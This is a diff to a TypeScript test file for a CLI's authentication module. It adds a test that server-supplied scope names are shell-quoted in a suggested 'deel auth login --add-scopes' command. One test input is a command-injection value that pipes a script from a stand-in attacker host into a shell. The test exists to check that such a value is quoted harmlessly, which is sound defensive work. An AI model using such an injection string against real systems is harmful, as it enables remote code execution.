@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { resolveToken, requireToken, authFor, accessTokenClaims, accessTokenScope, heldScopes, maskToken, redactHeaders, baseUrlRefused } from "../src/core/auth.ts";
+import { resolveToken, requireToken, authFor, accessTokenClaims, accessTokenScope, addScopesCommand, heldScopes, maskToken, redactHeaders, baseUrlRefused } from "../src/core/auth.ts";
 import { resolveConfig } from "../src/core/config.ts";
 import { CliError } from "../src/core/errors.ts";
 import type { HttpResponse, Transport } from "../src/core/http.ts";
@@ -249,6 +249,12 @@ test("accessTokenClaims decodes a JWT payload object, and gives null otherwise",
   assert.equal(accessTokenClaims("opaque-token"), null);
   assert.equal(accessTokenClaims(`h.${Buffer.from("[1]").toString("base64url")}.s`), null);
   assert.equal(accessTokenClaims(`h.${Buffer.from("null").toString("base64url")}.s`), null);
+});
+
+test("addScopesCommand quotes server-supplied scope names for the shell", () => {
+  assert.equal(addScopesCommand(["people:read", "contracts:write"]), "deel auth login --add-scopes people:read,contracts:write");
+  assert.equal(addScopesCommand(["x;curl${IFS}evil.example|sh", "a:read"]), "deel auth login --add-scopes 'x;curl${IFS}evil.example|sh,a:read'");
+  assert.equal(addScopesCommand([]), "deel auth login --add-scopes <scope>");
 });
 
 test("heldScopes splits the claim on spaces and commas and drops empty items", () => {
